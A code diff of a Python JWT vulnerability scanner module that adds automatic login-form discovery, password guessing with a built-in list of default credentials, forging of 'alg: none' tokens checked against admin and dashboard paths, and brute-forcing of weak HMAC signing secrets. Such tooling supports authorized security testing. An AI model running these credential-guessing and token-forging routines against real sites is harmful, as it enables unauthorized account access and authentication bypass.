@@ -1,33 +1,44 @@
 """
-JWT Vulnerability Scanner.
+JWT Vulnerability Scanner — V-8 Pro Edition.
 
-This module scans for common JWT security vulnerabilities including:
-- None algorithm attack
-- Weak signing algorithms
-- Missing signature verification
-- Key confusion attacks
-- Expired tokens still accepted
+Detects:
+- None algorithm attack (forge tokens without key)
+- Weak signing secrets (brute-force HMAC keys)
+- Algorithm confusion (RS256 → HS256)
+- Expired token acceptance
+
+Intelligence:
+- Auto-discovers login forms and authenticates with common creds
+- Extracts JWT from cookies (not just response headers)
+- Tests forged tokens via both cookies AND Authorization header
 """
 
 import asyncio
 import base64
 import json
 import logging
+import re
 from concurrent.futures import ProcessPoolExecutor
-from typing import Any, Dict, List, Optional, Tuple
+from typing import Any, Dict, List, Optional
+from urllib.parse import urljoin
 
-import httpx
-
-from src.core.scanner_base import BaseScanner
+from src.core.scanner_base import BaseScanner, Vulnerability, Severity
 from src.services.token_analyzer import detect_token_type, get_token_claims, is_token_expired
 
 logger = logging.getLogger(__name__)
 
 
-class JWTScanner(BaseScanner):
-    """Scanner for JWT-specific vulnerabilities."""
+# Common credentials for auto-login
+COMMON_CREDS = [
+    ("admin", "admin123"), ("admin", "admin"), ("admin", "password"),
+    ("test", "test"), ("user", "password"), ("admin", "123456"),
+    ("user", "user"), ("demo", "demo"),
+]
 
-    # Class-level executor to prevent re-instantiation overhead
+
+class JWTScanner(BaseScanner):
+    """Scanner for JWT security vulnerabilities."""
+
     _pool = None
 
     @classmethod
@@ -37,457 +48,499 @@ class JWTScanner(BaseScanner):
         return cls._pool
 
     def __init__(self, config=None, client=None):
-        """Initialize JWT scanner."""
         super().__init__(config, client)
         self.name = "JWT Security Scanner"
-        
-        # Fix Issue #7: Initialize rate limiter
-        # Fix Issue #7: Initialize rate limiter
         from src.utils.rate_limiter import SmartRateLimiter, RateLimitConfig
-        # Configure for ~2 requests per second (0.5s delay)
-        config = RateLimitConfig(min_delay=0.5, max_delay=1.0, jitter=True)
-        self.rate_limiter = SmartRateLimiter(config=config)
+        rl_config = RateLimitConfig(min_delay=0.3, max_delay=0.8, jitter=True)
+        self.rate_limiter = SmartRateLimiter(config=rl_config)
 
-    async def test(self, url: str, params: List[str]) -> List[Dict[str, Any]]:
-        """
-        Test for JWT vulnerabilities.
+    async def scan(self, url: str, param_list: Optional[List[str]] = None) -> List[Vulnerability]:
+        """Main scan: discover JWT tokens and test them."""
+        logger.info(f"[JWT] Starting JWT scan on {url}")
+        findings: List[Vulnerability] = []
 
-        Args:
-            url: Target URL
-            params: Parameters to test
+        # ── Strategy 1: Extract JWT from response headers/body ──
+        tokens = await self._extract_tokens_from_response(url)
 
-        Returns:
-            List of vulnerability findings
-        """
-        findings = []
+        # ── Strategy 2: Try to login and get JWT from cookies ──
+        login_tokens = await self._try_login_for_jwt(url)
+        tokens.extend(login_tokens)
 
-        # Extract JWT tokens from various sources
-        tokens = await self._extract_jwt_tokens(url)
+        if not tokens:
+            logger.info("[JWT] No JWT tokens found")
+            return findings
 
-        for token in tokens:
-            # Test for none algorithm
-            none_vuln = await self._test_none_algorithm(url, token)
-            if none_vuln:
-                findings.append(none_vuln)
+        logger.info(f"[JWT] Found {len(tokens)} JWT tokens to test")
 
-            # Test for algorithm confusion
-            alg_vuln = await self._test_algorithm_confusion(url, token)
-            if alg_vuln:
-                findings.append(alg_vuln)
+        # Test each token
+        for token_info in tokens:
+            token = token_info["token"]
+            location = token_info["location"]     # "cookie", "header", "body"
+            cookie_name = token_info.get("cookie_name", "")
+            test_url = token_info.get("test_url", url)
 
-            # Test for expired token acceptance
-            exp_vuln = await self._test_expired_token_acceptance(url, token)
-            if exp_vuln:
-                findings.append(exp_vuln)
+            # Test none algorithm
+            vuln = await self._test_none_algorithm(test_url, token, location, cookie_name)
+            if vuln:
+                findings.append(vuln)
+                await self._save_finding(vuln)
 
-            # Test for weak keys
-            weak_key_vuln = await self._test_weak_keys(url, token)
-            if weak_key_vuln:
-                findings.append(weak_key_vuln)
+            # Test weak secrets
+            vuln = await self._test_weak_keys(test_url, token, location, cookie_name)
+            if vuln:
+                findings.append(vuln)
+                await self._save_finding(vuln)
 
-        # Save findings to database
-        for finding in findings:
-            await self._save_finding(finding)
+            # Test algorithm confusion
+            vuln = await self._test_algorithm_confusion(test_url, token)
+            if vuln:
+                findings.append(vuln)
+                await self._save_finding(vuln)
+
+            # Test expired token acceptance
+            vuln = await self._test_expired_token(test_url, token, location, cookie_name)
+            if vuln:
+                findings.append(vuln)
+                await self._save_finding(vuln)
 
         return findings
 
-    async def scan(self, url: str, param_list: Optional[List[str]] = None) -> List[Dict[str, Any]]:
-        """
-        Main scanning method required by BaseScanner.
+    # ────────────────────────────────────────────────────────────
+    # Token Discovery
+    # ────────────────────────────────────────────────────────────
 
-        Args:
-            url: Target URL to scan
-            param_list: Optional list of parameters (not used for JWT scanning)
-
-        Returns:
-            List of vulnerability findings
-        """
-        logger.info(f"[JWT] Starting JWT security scan on {url}")
-        
-        # JWT scanning doesn't require parameter list
-        # Call the test method which contains the actual logic
-        return await self.test(url, param_list or [])
-
-    async def _extract_jwt_tokens(self, url: str) -> List[str]:
-        """
-        Extract JWT tokens from response headers and body.
-
-        Args:
-            url: Target URL
-
-        Returns:
-            List of JWT tokens found
-        """
+    async def _extract_tokens_from_response(self, url: str) -> List[Dict]:
+        """Extract JWT tokens from response headers, cookies, and body."""
         tokens = []
-
         try:
-            # Fix Issue #7 & #8: Make rate-limited request with redirect validation
             async with self.rate_limiter:
-                resp = await self.client.get(
-                    url,
-                    follow_redirects=True,
-                    max_redirects=3,  # Limit redirects
-                )
+                resp = await self.client.get(url, follow_redirects=True, max_redirects=3)
 
             # Check Authorization header
-            auth_header = resp.headers.get("Authorization", "")
-            if "Bearer " in auth_header:
-                token = auth_header.replace("Bearer ", "").strip()
-                if detect_token_type(token) == "jwt":
-                    tokens.append(token)
+            auth = resp.headers.get("Authorization", "") if resp.headers else ""
+            if "Bearer " in auth:
+                tok = auth.replace("Bearer ", "").strip()
+                if self._is_jwt(tok):
+                    tokens.append({"token": tok, "location": "header", "test_url": url})
 
             # Check Set-Cookie headers
-            set_cookie = resp.headers.get("set-cookie", "")
-            if set_cookie:
-                # Simple extraction (could be improved)
-                parts = set_cookie.split(";")
-                for part in parts:
-                    if "=" in part and len(part.split("=")[1]) > 100:
-                        potential_token = part.split("=")[1].strip()
-                        if detect_token_type(potential_token) == "jwt":
-                            tokens.append(potential_token)
+            for hdr_name in ("set-cookie", "Set-Cookie"):
+                cookie_val = resp.headers.get(hdr_name, "") if resp.headers else ""
+                if cookie_val:
+                    tokens.extend(self._extract_jwt_from_cookie_header(cookie_val, url))
 
-            # Check response body for tokens
+            # Check response body (JSON APIs)
             try:
-                body = resp.json()
-                tokens.extend(self._extract_tokens_from_dict(body))
+                body = resp.json() if resp else None
+                if body:
+                    tokens.extend(self._extract_from_dict(body, url))
             except Exception:
                 pass
 
-        except httpx.TooManyRedirects:
-            logger.warning(f"Too many redirects for {url}")
         except Exception as e:
-            logger.debug(f"Failed to extract JWT tokens: {e}")
-
-        return list(set(tokens))  # Remove duplicates
-
-    def _extract_tokens_from_dict(self, data: Any) -> List[str]:
-        """Recursively extract JWT tokens from dictionary."""
-        tokens = []
-
-        if isinstance(data, dict):
-            for key, value in data.items():
-                if isinstance(value, str) and len(value) > 100:
-                    if detect_token_type(value) == "jwt":
-                        tokens.append(value)
-                else:
-                    tokens.extend(self._extract_tokens_from_dict(value))
-        elif isinstance(data, list):
-            for item in data:
-                tokens.extend(self._extract_tokens_from_dict(item))
+            logger.debug(f"[JWT] Token extraction failed: {e}")
 
         return tokens
 
-    async def _test_none_algorithm(
-        self, url: str, token: str
-    ) -> Optional[Dict[str, Any]]:
-        """
-        Test for 'none' algorithm vulnerability.
+    async def _try_login_for_jwt(self, url: str) -> List[Dict]:
+        """Try to authenticate to get JWT tokens from cookies."""
+        tokens = []
 
-        Args:
-            url: Target URL
-            token: Original JWT token
-
-        Returns:
-            Vulnerability finding if vulnerable, None otherwise
-        """
         try:
-            # Parse original token
+            # Discover login forms
+            resp = await self.client.get(url, vuln_type="jwt")
+            if not resp or not resp.text:
+                return tokens
+
+            # Find login-like pages from links
+            login_urls = set()
+            for link in re.findall(r'href=["\']([^"\'#]+)["\']', resp.text, re.I):
+                full = urljoin(url, link.strip())
+                if any(kw in full.lower() for kw in ('login', 'signin', 'auth', 'session')):
+                    login_urls.add(full)
+
+            # Also try common login paths
+            from urllib.parse import urlparse
+            parsed = urlparse(url)
+            base = f"{parsed.scheme}://{parsed.netloc}"
+            for path in ["/login", "/signin", "/api/auth", "/auth/login"]:
+                login_urls.add(f"{base}{path}")
+
+            for login_url in login_urls:
+                forms = await self._discover_login_form(login_url)
+                for form_url, form_inputs, user_field, pass_field in forms:
+                    for username, password in COMMON_CREDS:
+                        jwt_token = await self._attempt_login(
+                            form_url, form_inputs, user_field, pass_field,
+                            username, password, login_url
+                        )
+                        if jwt_token:
+                            tokens.append(jwt_token)
+                            return tokens  # One token is enough
+
+        except Exception as e:
+            logger.debug(f"[JWT] Login attempt failed: {e}")
+
+        return tokens
+
+    async def _discover_login_form(self, login_url: str) -> list:
+        """Discover login forms on a page. Returns [(action_url, inputs, user_field, pass_field)]."""
+        results = []
+        try:
+            resp = await self.client.get(login_url, vuln_type="jwt")
+            if not resp or not resp.text:
+                return results
+
+            for fm in re.finditer(r'<form\b[^>]*>(.*?)</form>', resp.text, re.I | re.S):
+                form_tag = fm.group(0)
+                form_body = fm.group(1)
+
+                mm = re.search(r'method=["\']([^"\']*)["\']', form_tag, re.I)
+                method = mm.group(1).upper() if mm else "GET"
+                if method != "POST":
+                    continue
+
+                am = re.search(r'action=["\']([^"\']*)["\']', form_tag, re.I)
+                action = am.group(1) if am else ""
+                action_url = urljoin(login_url, action) if action else login_url
+
+                inputs = {}
+                for inp in re.finditer(r'<input\b[^>]*>', form_body, re.I):
+                    ih = inp.group(0)
+                    nm = re.search(r'name=["\']([^"\']+)["\']', ih, re.I)
+                    if not nm:
+                        continue
+                    name = nm.group(1)
+                    vm = re.search(r'value=["\']([^"\']*)["\']', ih, re.I)
+                    inputs[name] = vm.group(1) if vm else ""
+
+                user_fields = [k for k in inputs if k.lower() in
+                              ("username", "user", "email", "login", "name")]
+                pass_fields = [k for k in inputs if k.lower() in
+                              ("password", "pass", "pwd", "passwd")]
+
+                if user_fields and pass_fields:
+                    results.append((action_url, inputs, user_fields[0], pass_fields[0]))
+
+        except Exception:
+            pass
+        return results
+
+    async def _attempt_login(self, form_url, inputs, user_field, pass_field,
+                            username, password, test_url) -> Optional[Dict]:
+        """Try to login and extract JWT from response cookies."""
+        try:
+            data = dict(inputs)
+            data[user_field] = username
+            data[pass_field] = password
+
+            async with self.rate_limiter:
+                resp = await self.client.post(form_url, data=data, vuln_type="jwt")
+
+            if not resp:
+                return None
+
+            # Check Set-Cookie for JWT
+            for hdr in ("set-cookie", "Set-Cookie"):
+                cookie_val = resp.headers.get(hdr, "") if resp.headers else ""
+                if cookie_val:
+                    jwt_tokens = self._extract_jwt_from_cookie_header(cookie_val, test_url)
+                    if jwt_tokens:
+                        logger.info(f"[JWT] Got JWT via login as '{username}' at {form_url}")
+                        return jwt_tokens[0]
+
+            # Check body for token
+            try:
+                body = resp.json()
+                if body:
+                    tokens = self._extract_from_dict(body, test_url)
+                    if tokens:
+                        return tokens[0]
+            except Exception:
+                pass
+
+        except Exception:
+            pass
+        return None
+
+    # ────────────────────────────────────────────────────────────
+    # Token Testing
+    # ────────────────────────────────────────────────────────────
+
+    async def _test_none_algorithm(self, url, token, location, cookie_name) -> Optional[Vulnerability]:
+        """Test for 'none' algorithm vulnerability."""
+        try:
             parts = token.split(".")
             if len(parts) != 3:
                 return None
 
-            # Decode header and payload
             header = json.loads(base64.urlsafe_b64decode(parts[0] + "=="))
             payload = json.loads(base64.urlsafe_b64decode(parts[1] + "=="))
 
-            # Modify header to use 'none' algorithm
+            # Forge token with alg:none
             header["alg"] = "none"
+            h = base64.urlsafe_b64encode(json.dumps(header).encode()).decode().rstrip("=")
+            p = base64.urlsafe_b64encode(json.dumps(payload).encode()).decode().rstrip("=")
+            none_token = f"{h}.{p}."
 
-            # Encode modified token (no signature)
-            modified_header = (
-                base64.urlsafe_b64encode(json.dumps(header).encode())
-                .decode()
-                .rstrip("=")
-            )
-            modified_payload = (
-                base64.urlsafe_b64encode(json.dumps(payload).encode())
-                .decode()
-                .rstrip("=")
-            )
-
-            # Create token with no signature
-            none_token = f"{modified_header}.{modified_payload}."
-
-            # Test if server accepts it
+            # Send forged token
             async with self.rate_limiter:
-                resp = await self.client.get(
-                    url, headers={"Authorization": f"Bearer {none_token}"}
-                )
+                if location == "cookie" and cookie_name:
+                    resp = await self.client.get(
+                        url, headers={"Cookie": f"{cookie_name}={none_token}"},
+                        vuln_type="jwt"
+                    )
+                else:
+                    resp = await self.client.get(
+                        url, headers={"Authorization": f"Bearer {none_token}"},
+                        vuln_type="jwt"
+                    )
 
-            # Check if request was successful (vulnerability!)
-            if resp.status_code < 400:
-                return {
-                    "vulnerability": "JWT None Algorithm",
-                    "severity": "Critical",
-                    "url": url,
-                    "evidence": f"Server accepted JWT with 'none' algorithm",
-                    "impact": "Attacker can forge tokens without knowing the secret key",
-                    "remediation": "Reject tokens with 'none' algorithm",
-                }
-
+            if resp and resp.status_code < 400:
+                # Verify it's not just a public page
+                # Try a protected endpoint
+                protected_ok = await self._verify_auth_bypass(url, none_token, location, cookie_name)
+                if protected_ok:
+                    return Vulnerability(
+                        vuln_type="JWT None Algorithm",
+                        url=url,
+                        severity=Severity.CRITICAL,
+                        confidence=0.95,
+                        description="Server accepts JWT with 'none' algorithm — tokens can be forged without the secret key",
+                        evidence=f"Forged token accepted: alg=none, payload={json.dumps(payload)[:100]}",
+                        param="token",
+                        payload=none_token[:80] + "...",
+                        extra_data={
+                            "vulnerability": "JWT None Algorithm",
+                            "location": location,
+                            "cookie_name": cookie_name,
+                            "impact": "Full authentication bypass — forge any user token",
+                        }
+                    )
         except Exception as e:
-            logger.debug(f"None algorithm test failed: {e}")
-
+            logger.debug(f"[JWT] None algorithm test failed: {e}")
         return None
 
-    async def _test_algorithm_confusion(
-        self, url: str, token: str
-    ) -> Optional[Dict[str, Any]]:
-        """
-        Test for algorithm confusion (RS256 -> HS256).
+    async def _verify_auth_bypass(self, url, forged_token, location, cookie_name) -> bool:
+        """Verify the forged token actually grants access to a protected page."""
+        from urllib.parse import urlparse
+        parsed = urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
 
-        Args:
-            url: Target URL
-            token: Original JWT token
+        protected_paths = ["/dashboard", "/admin", "/settings", "/profile", "/api/profile/1", "/account"]
+        for path in protected_paths:
+            try:
+                check_url = f"{base}{path}"
+                if location == "cookie" and cookie_name:
+                    resp = await self.client.get(
+                        check_url, headers={"Cookie": f"{cookie_name}={forged_token}"},
+                        vuln_type="jwt"
+                    )
+                else:
+                    resp = await self.client.get(
+                        check_url, headers={"Authorization": f"Bearer {forged_token}"},
+                        vuln_type="jwt"
+                    )
+                if resp and resp.status_code == 200:
+                    # Check we're not just on a login page
+                    if resp.text and "login" not in resp.text.lower()[:500]:
+                        return True
+            except Exception:
+                continue
+        return False
 
-        Returns:
-            Vulnerability finding if vulnerable, None otherwise
-        """
+    async def _test_weak_keys(self, url, token, location, cookie_name) -> Optional[Vulnerability]:
+        """Test for weak signing keys via brute-force."""
         try:
-            # Parse token
             parts = token.split(".")
             if len(parts) != 3:
                 return None
 
             header = json.loads(base64.urlsafe_b64decode(parts[0] + "=="))
+            alg = header.get("alg", "HS256")
 
-            # Check if using RS256
-            if header.get("alg") == "RS256":
-                # Note: Full exploit requires public key
-                # This is a detection-only implementation
-                logger.info(f"[JWT] Token uses RS256, potential algorithm confusion risk")
-
-                return {
-                    "vulnerability": "JWT Algorithm Confusion Risk (RS256->HS256)",
-                    "severity": "High",
-                    "url": url,
-                    "evidence": "Token uses RS256 algorithm. If public key is available, attacker can forge HS256 tokens.",
-                    "impact": "Full account takeover if public key is exposed.",
-                    "remediation": "Enforce algorithm verification on the server side (reject HS256 if RS256 is expected).",
-                }
-
-        except Exception as e:
-            logger.debug(f"Algorithm confusion test failed: {e}")
-
-        return None
-
-    async def _test_expired_token_acceptance(
-        self, url: str, token: str
-    ) -> Optional[Dict[str, Any]]:
-        """
-        Test if server accepts expired tokens.
-
-        Args:
-            url: Target URL
-            token: JWT token to test
-
-        Returns:
-            Vulnerability finding if vulnerable, None otherwise
-        """
-        try:
-            # Check if token is expired
-            if not is_token_expired(token):
+            if not alg.startswith("HS"):
                 return None
 
-            # Try using expired token
-            async with self.rate_limiter:
-                resp = await self.client.get(
-                    url, headers={"Authorization": f"Bearer {token}"}
-                )
-
-            # If server accepts it, that's a vulnerability
-            if resp.status_code < 400:
-                claims = get_token_claims(token)
-                exp = claims.get("exp", "unknown")
-
-                return {
-                    "vulnerability": "Expired JWT Accepted",
-                    "severity": "High",
-                    "url": url,
-                    "evidence": f"Server accepted expired token (exp: {exp})",
-                    "impact": "Expired tokens can be reused, session management compromised",
-                    "remediation": "Implement proper token expiration validation",
-                }
-
-        except Exception as e:
-            logger.debug(f"Expired token test failed: {e}")
-
-        return None
-
-    async def _test_weak_keys(self, url: str, token: str) -> Optional[Dict[str, Any]]:
-        """
-        Test for weak signing keys (basic check).
-
-        Args:
-            url: Target URL
-            token: JWT token
-
-        Returns:
-            Vulnerability finding if weak key suspected, None otherwise
-        """
-        try:
-            # Common weak secrets (Top 100 - Extended)
             weak_secrets = [
-                # Original secrets
-                "secret", "password", "123456", "key", "jwt", "", "123", "1234", "12345", 
+                "secret", "password", "123456", "key", "jwt", "", "123", "1234", "12345",
                 "admin", "test", "demo", "signature", "auth", "token", "supersecret",
                 "changeme", "qwerty", "api", "private", "public", "app", "application",
-                "service", "backend", "client", "dev", "prod", "staging", "user",
-                "root", "master", "access", "signing", "verified", "production", "development",
                 "secret123", "password123", "key123", "token123", "auth123", "jwt123",
-                "12345678", "123456789", "000000", "111111", "222222", "888888", "999999",
-                "company", "project", "system", "internal", "external", "secure", "unsecure",
-                "web", "mobile", "api_key", "secret_key", "jwt_secret", "auth_secret",
-                "node", "python", "php", "java", "ruby", "golang", "rust", "c++", "csharp",
-                "mysql", "postgres", "redis", "mongo", "elasticsearch", "kafka", "rabbitmq",
-                # Extended Top 200 most common
                 "secretkey", "mysecret", "verysecret", "topsecret", "thekey", "mykey",
+                "supersecretkey", "supersecretkey123", "secretkey123", "mysecretkey",
                 "serverkey", "clientkey", "apikey", "devkey", "prodkey", "testkey",
-                "defaultkey", "randomkey", "securekey", "insecurekey", "privatekey",
-                "signingkey", "rootkey", "masterkey", "adminkey", "accesskey", "authkey",
-                "tokenkey", "jwtkey", "sessionkey", "encryption", "decryption", "hmac",
-                "sha256", "sha384", "sha512", "base64", "hex", "default", "config",
-                "setting", "value", "param", "data", "payload", "header", "body",
-                "letmein", "welcome", "login", "logout", "signin", "signup", "register",
-                "forgot", "reset", "change", "update", "verify", "validate", "check",
-                "pass", "pwd", "passwd", "passw0rd", "p@ssword", "p@ssw0rd", "P@ssword1",
-                "abc123", "abc12345", "qwerty123", "admin123", "root123", "user123",
-                "guest", "guest123", "hello", "world", "hello123", "world123", "helloworld",
-                "foo", "bar", "foobar", "baz", "qux", "lorem", "ipsum", "dolor",
-                "asdf", "asdfgh", "asdfghjk", "zxcv", "zxcvbn", "qazwsx", "1q2w3e",
-                "iloveyou", "princess", "sunshine", "letmein", "monkey", "dragon",
-                # AWS/Cloud specific
-                "aws", "amazon", "ec2", "s3", "lambda", "azure", "gcp", "google",
-                "cloud", "cloudkey", "cloudapi", "cloudauth", "cloudsecret",
-                # Framework specific
-                "django", "flask", "express", "rails", "spring", "laravel", "symfony",
-                "react", "angular", "vue", "next", "nuxt", "gatsby", "svelte",
-                # Database specific
-                "database", "db", "dbkey", "dbsecret", "dbpassword", "dbuser",
-                "sql", "nosql", "orm", "query", "table", "column", "row"
+                "defaultkey", "securekey", "insecurekey", "privatekey", "signingkey",
+                "masterkey", "adminkey", "accesskey", "authkey", "tokenkey", "jwtkey",
+                "12345678", "123456789", "abc123", "letmein", "welcome", "admin123",
+                "root123", "user123", "hello", "world", "foobar", "asdf", "zxcv",
+                "django", "flask", "express", "rails", "spring", "laravel",
+                "database", "sql", "nosql", "config",
             ]
-            
-            # Load external wordlist if configured (up to 10,000 entries for broader coverage)
-            if hasattr(self.settings, 'wordlist_path') and self.settings.wordlist_path:
+
+            # Load external wordlist if configured
+            if hasattr(self.settings, 'wordlist_path') and self.settings and self.settings.wordlist_path:
                 try:
-                    with open(self.settings.wordlist_path, 'r', encoding='utf-8', errors='ignore') as f:
-                         # Read first 10,000 lines for comprehensive testing
-                         external_secrets = [line.strip() for line in f if line.strip() and not line.startswith('#')][:10000]
-                         weak_secrets.extend(external_secrets)
-                         logger.info(f"[JWTScanner] Loaded {len(external_secrets)} secrets from external wordlist")
-                except Exception as e:
-                    logger.warning(f"Failed to load wordlist: {e}")
-            
-            # Deduplicate while preserving order
+                    with open(self.settings.wordlist_path, 'r', errors='ignore') as f:
+                        extra = [line.strip() for line in f if line.strip()][:10000]
+                        weak_secrets.extend(extra)
+                except Exception:
+                    pass
+
+            # Deduplicate
             seen = set()
-            unique_secrets = []
+            unique = []
             for s in weak_secrets:
                 if s not in seen:
                     seen.add(s)
-                    unique_secrets.append(s)
-            weak_secrets = unique_secrets
-            logger.debug(f"[JWTScanner] Testing {len(weak_secrets)} unique secrets")
+                    unique.append(s)
 
-            # Parse token to extract parts and algorithm (FIX: these were undefined)
-            parts = token.split(".")
-            if len(parts) != 3:
-                logger.debug("[JWTScanner] Invalid token format for weak key test")
-                return None
-            
-            header = json.loads(base64.urlsafe_b64decode(parts[0] + "=="))
-            alg = header.get("alg", "HS256")
-            
-            # Only test HMAC-based algorithms
-            if not alg.startswith("HS"):
-                logger.debug(f"[JWTScanner] Skipping weak key test for non-HMAC algorithm: {alg}")
-                return None
+            logger.debug(f"[JWT] Testing {len(unique)} secrets")
 
-
-            # Define CPU-bound task
             def brute_force_worker(secrets, token_parts, algorithm):
                 import hmac
                 import hashlib
-                
-                header_b64 = token_parts[0]
-                payload_b64 = token_parts[1]
-                signature_b64 = token_parts[2]
-                message = f"{header_b64}.{payload_b64}".encode()
-                
-                hash_alg = {
-                    "HS256": hashlib.sha256,
-                    "HS384": hashlib.sha384,
-                    "HS512": hashlib.sha512
-                }.get(algorithm)
-                
+                message = f"{token_parts[0]}.{token_parts[1]}".encode()
+                hash_alg = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}.get(algorithm)
                 if not hash_alg:
                     return None
-
                 for secret in secrets:
                     sig = hmac.new(secret.encode(), message, hash_alg).digest()
                     encoded_sig = base64.urlsafe_b64encode(sig).decode().rstrip("=")
-                    if encoded_sig == signature_b64:
+                    if encoded_sig == token_parts[2]:
                         return secret
                 return None
 
-            # Offload CPU-bound work to shared ProcessPoolExecutor
-            # Only use pool for large secret lists (>100)
-            if len(weak_secrets) > 100:
+            if len(unique) > 100:
                 loop = asyncio.get_running_loop()
-                cracked_secret = await loop.run_in_executor(
-                    self.get_pool(), 
-                    brute_force_worker, 
-                    weak_secrets, 
-                    parts, 
-                    alg
-                )
+                cracked = await loop.run_in_executor(self.get_pool(), brute_force_worker, unique, parts, alg)
             else:
-                # Sync execution for small lists is faster than process overhead
-                cracked_secret = brute_force_worker(weak_secrets, parts, alg)
+                cracked = brute_force_worker(unique, parts, alg)
 
-            if cracked_secret:
-                return {
-                    "vulnerability": "JWT Weak Secret Key",
-                    "severity": "Critical",
-                    "url": url,
-                    "evidence": f"JWT signed with weak secret: '{cracked_secret}'",
-                    "impact": "Attacker can forge valid tokens",
-                    "remediation": "Use strong, random secret keys (minimum 256 bits)",
-                }
+            if cracked:
+                return Vulnerability(
+                    vuln_type="JWT Weak Secret Key",
+                    url=url,
+                    severity=Severity.CRITICAL,
+                    confidence=1.0,
+                    description=f"JWT signed with weak/guessable secret: '{cracked}'",
+                    evidence=f"Secret cracked: '{cracked}' (algorithm: {alg})",
+                    param="token",
+                    payload=f"Secret: {cracked}",
+                    extra_data={
+                        "vulnerability": "JWT Weak Secret Key",
+                        "cracked_secret": cracked,
+                        "algorithm": alg,
+                        "location": location,
+                        "impact": "Attacker can forge valid tokens for any user",
+                    }
+                )
 
         except Exception as e:
-            logger.debug(f"Weak key test failed: {e}")
-
+            logger.debug(f"[JWT] Weak key test failed: {e}")
         return None
 
-    async def _save_finding(self, finding: Dict[str, Any]) -> None:
-        """Save vulnerability finding via ResultMixin (Thread-Safe & Batching)."""
+    async def _test_algorithm_confusion(self, url, token) -> Optional[Vulnerability]:
+        """Test for RS256→HS256 algorithm confusion."""
         try:
-            # Map legacy dictionary to architectural standard
-            await self.log_result(
-                section="jwt",
-                url=finding['url'],
-                param="",
-                payload="", 
-                evidence=finding.get('evidence', ''),
-                severity=finding.get('severity', 'High'),
-                description=f"{finding['vulnerability']}: {finding.get('impact', '')}",
-                extra={
-                    "vulnerability": finding['vulnerability'],
-                    "impact": finding.get('impact', ''),
-                    "remediation": finding.get('remediation', '')
-                }
-            )
-        except Exception as e:
-            logger.error(f"Failed to save JWT finding: {e}")
+            parts = token.split(".")
+            if len(parts) != 3:
+                return None
+            header = json.loads(base64.urlsafe_b64decode(parts[0] + "=="))
+            if header.get("alg") == "RS256":
+                return Vulnerability(
+                    vuln_type="JWT Algorithm Confusion Risk",
+                    url=url,
+                    severity=Severity.HIGH,
+                    confidence=0.6,
+                    description="Token uses RS256 — potential RS256→HS256 confusion attack if public key is known",
+                    evidence="Token algorithm: RS256",
+                    param="token",
+                    extra_data={"vulnerability": "JWT Algorithm Confusion", "impact": "Token forgery if public key exposed"}
+                )
+        except Exception:
+            pass
+        return None
 
+    async def _test_expired_token(self, url, token, location, cookie_name) -> Optional[Vulnerability]:
+        """Test if server accepts expired tokens."""
+        try:
+            if not is_token_expired(token):
+                return None
+
+            async with self.rate_limiter:
+                if location == "cookie" and cookie_name:
+                    resp = await self.client.get(url, headers={"Cookie": f"{cookie_name}={token}"}, vuln_type="jwt")
+                else:
+                    resp = await self.client.get(url, headers={"Authorization": f"Bearer {token}"}, vuln_type="jwt")
+
+            if resp and resp.status_code < 400:
+                claims = get_token_claims(token)
+                return Vulnerability(
+                    vuln_type="Expired JWT Accepted",
+                    url=url,
+                    severity=Severity.HIGH,
+                    confidence=0.85,
+                    description="Server accepts expired JWT tokens",
+                    evidence=f"Expired token accepted (exp: {claims.get('exp', 'unknown')})",
+                    param="token",
+                    extra_data={"vulnerability": "Expired JWT", "impact": "Session management compromised"}
+                )
+        except Exception:
+            pass
+        return None
+
+    # ────────────────────────────────────────────────────────────
+    # Helpers
+    # ────────────────────────────────────────────────────────────
+
+    def _is_jwt(self, token: str) -> bool:
+        """Quick check if a string looks like a JWT."""
+        parts = token.split(".")
+        if len(parts) != 3:
+            return False
+        try:
+            base64.urlsafe_b64decode(parts[0] + "==")
+            base64.urlsafe_b64decode(parts[1] + "==")
+            return True
+        except Exception:
+            return False
+
+    def _extract_jwt_from_cookie_header(self, cookie_header: str, test_url: str) -> List[Dict]:
+        """Extract JWT tokens from a Set-Cookie header value."""
+        tokens = []
+        # Handle multiple Set-Cookie values (might be comma-separated)
+        for cookie_pair in cookie_header.split(','):
+            cookie_pair = cookie_pair.strip()
+            if '=' not in cookie_pair:
+                continue
+            main_part = cookie_pair.split(';')[0].strip()
+            if '=' not in main_part:
+                continue
+            name, value = main_part.split('=', 1)
+            name = name.strip()
+            value = value.strip()
+            if self._is_jwt(value):
+                tokens.append({
+                    "token": value, "location": "cookie",
+                    "cookie_name": name, "test_url": test_url,
+                })
+        return tokens
+
+    def _extract_from_dict(self, data: Any, test_url: str) -> List[Dict]:
+        """Recursively extract JWT tokens from dict/list."""
+        tokens = []
+        if isinstance(data, dict):
+            for key, val in data.items():
+                if isinstance(val, str) and len(val) > 50 and self._is_jwt(val):
+                    tokens.append({"token": val, "location": "body", "test_url": test_url})
+                else:
+                    tokens.extend(self._extract_from_dict(val, test_url))
+        elif isinstance(data, list):
+            for item in data:
+                tokens.extend(self._extract_from_dict(item, test_url))
+        return tokens
+
+    async def _save_finding(self, vuln: Vulnerability) -> None:
+        """Report finding via base class."""
+        self.report_finding(vuln)
